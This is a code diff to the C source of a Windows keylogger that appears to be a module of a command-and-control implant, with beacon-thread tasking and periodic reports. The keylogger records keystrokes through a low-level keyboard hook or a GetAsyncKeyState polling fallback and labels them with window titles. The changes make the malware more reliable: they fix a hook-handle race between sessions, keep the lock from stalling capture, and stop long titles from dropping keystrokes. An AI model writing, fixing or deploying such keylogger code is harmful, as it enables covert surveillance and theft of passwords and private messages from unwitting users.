@@ -60,7 +60,6 @@ typedef struct {
     HANDLE   thread;       /* capture thread (hook or poll) */
     volatile LONG quit;     /* stop requested (capture thread reads) */
     volatile LONG hook_ready; /* hook thread: 1 installed, -1 failed */
-    HHOOK    hook;
     ULONGLONG last_flush_tick; /* kl_now_ms() at the last report */
 
     /* capture-thread-only: */
@@ -426,7 +425,23 @@ static void kl_record_key(int vk)
                                        1) > 0) {
                 char *u = kl_w2a(title);
                 if (u) {
-                    KL_FMT("[window: %s]\n", u);
+                    /* Budget the title against the KEY line that must
+                     * still fit: a near-cap multibyte title used to
+                     * eat the whole line and drop the keystroke with
+                     * it. Cut at a UTF-8 boundary, not mid-character. */
+                    size_t room = sizeof(line) - n;
+                    size_t key_reserve = sizeof(key) + 4;
+                    size_t budget =
+                        room > key_reserve + 12 ? room - key_reserve - 12 : 0;
+                    if (budget) {
+                        size_t ul = strlen(u);
+                        if (ul > budget) {
+                            while (budget && ((unsigned char)u[budget] & 0xC0) == 0x80) {
+                                budget--;
+                            }
+                        }
+                        KL_FMT("[window: %.*s]\n", (int)budget, u);
+                    }
                     xfree(u);
                 }
             }
@@ -466,11 +481,16 @@ static DWORD WINAPI kl_hook_thread(LPVOID arg)
     /* WH_KEYBOARD_LL: the hook proc runs on the INSTALLING thread while
      * it pumps messages. PeekMessage(PM_REMOVE) retrieves the queued
      * hook messages (which is what invokes the proc); the messages
-     * themselves are discarded. */
-    g_kl.hook = api.SetWindowsHookExW(WH_KEYBOARD_LL, kl_hook_proc,
-                                      api.GetModuleHandleA(NULL), 0);
-    InterlockedExchange(&g_kl.hook_ready, g_kl.hook ? 1 : -1);
-    if (!g_kl.hook) {
+     * themselves are discarded.
+     *
+     * The thread OWNS its hook handle locally: writing the session
+     * global outside the lock let a lagging thread from a previous
+     * session unhook (and clear) a NEW session's hook. The global is
+     * bookkeeping only (published under the lock by keylog_start). */
+    HHOOK hook = api.SetWindowsHookExW(WH_KEYBOARD_LL, kl_hook_proc,
+                                       api.GetModuleHandleA(NULL), 0);
+    InterlockedExchange(&g_kl.hook_ready, hook ? 1 : -1);
+    if (!hook) {
         return 0;
     }
     MSG m;
@@ -480,8 +500,7 @@ static DWORD WINAPI kl_hook_thread(LPVOID arg)
         }
         api.Sleep(10);
     }
-    api.UnhookWindowsHookEx(g_kl.hook);
-    g_kl.hook = NULL;
+    api.UnhookWindowsHookEx(hook); /* its own handle, always */
     return 0;
 }
 
@@ -544,15 +563,25 @@ int keylog_start(uint64_t task_id, uint32_t interval, uint32_t max_bytes,
     g_kl.last_fg = NULL;
     g_kl.quit = 0;
     g_kl.hook_ready = 0;
-    g_kl.hook = NULL;
     g_kl.thread = NULL;
     g_kl.last_flush_tick = kl_now_ms();
+    /* The session is live from here: start/stop/flush/pump all run on
+     * the beacon thread, so nothing races the provisional state, and
+     * the capture thread's first keystrokes append immediately instead
+     * of blocking behind setup. */
+    g_kl.active = 1;
+    g_kl.mode = KEYLOG_MODE_POLL;
+    kl_unlock();
 
-    /* hook first, polling fallback (the result reports which won) */
+    /* hook first, polling fallback (the result reports which won).
+     * Thread setup + the install wait run OUTSIDE the spinlock: the
+     * hook thread takes kl_lock for every keystroke, and holding the
+     * lock across the (up-to-one-second) install wait stalled it. */
     keylog_mode mode = KEYLOG_MODE_POLL;
+    HANDLE thread = NULL;
     if (kl_hook_available()) {
-        g_kl.thread = api.CreateThread(NULL, 0, kl_hook_thread, NULL, 0, NULL);
-        if (g_kl.thread) {
+        thread = api.CreateThread(NULL, 0, kl_hook_thread, NULL, 0, NULL);
+        if (thread) {
             /* wait (briefly) for the install to settle: 1 installed,
              * -1 failed; SetWindowsHookExW is synchronous, so this is
              * milliseconds in practice */
@@ -566,25 +595,32 @@ int keylog_start(uint64_t task_id, uint32_t interval, uint32_t max_bytes,
             } else {
                 /* install failed (or the thread is wedged): join it and
                  * fall back to polling */
-                api.WaitForSingleObject(g_kl.thread, 2000);
-                api.CloseHandle(g_kl.thread);
-                g_kl.thread = NULL;
+                api.WaitForSingleObject(thread, 2000);
+                api.CloseHandle(thread);
+                thread = NULL;
             }
         }
     }
-    if (mode == KEYLOG_MODE_POLL) {
-        if (!api.CreateThread) {
-            kl_unlock();
-            return -1;
-        }
-        g_kl.thread = api.CreateThread(NULL, 0, kl_poll_thread, NULL, 0, NULL);
-        if (!g_kl.thread) {
-            kl_unlock();
-            return -1;
+    if (mode == KEYLOG_MODE_POLL && !thread) {
+        /* The poll loop calls GetAsyncKeyState every tick: require the
+         * slot (a host without user32 would NULL-deref the thread). */
+        if (api.CreateThread && api.GetAsyncKeyState) {
+            thread = api.CreateThread(NULL, 0, kl_poll_thread, NULL, 0, NULL);
         }
     }
+    if (!thread) {
+        kl_lock();
+        g_kl.active = 0;
+        g_kl.mode = KEYLOG_MODE_POLL;
+        kl_unlock();
+        if (mode_out) {
+            *mode_out = KEYLOG_MODE_POLL;
+        }
+        return -1;
+    }
 
-    g_kl.active = 1;
+    kl_lock();
+    g_kl.thread = thread;
     g_kl.mode = mode;
     kl_unlock();
     if (mode_out) {
@@ -605,7 +641,9 @@ int keylog_stop(strbuf *out)
     kl_unlock();
 
     /* join the capture thread (the hook loop exits within ~10 ms, the
-     * poll loop within one tick); the hook comes down with it */
+     * poll loop within one tick); the hook thread unhooks ITS OWN
+     * handle on the way out, so a lagging thread from a previous
+     * session can never strand a new one's hook */
     if (thread) {
         api.WaitForSingleObject(thread, 2000);
         api.CloseHandle(thread);
@@ -620,7 +658,6 @@ int keylog_stop(strbuf *out)
     g_kl.len = g_kl.cap = 0;
     g_kl.delta_from = g_kl.dropped_pending = 0;
     g_kl.thread = NULL;
-    g_kl.hook = NULL;
     g_kl.active = 0;
     g_kl.interval = g_kl.max_bytes = 0;
     g_kl.task_id = 0;
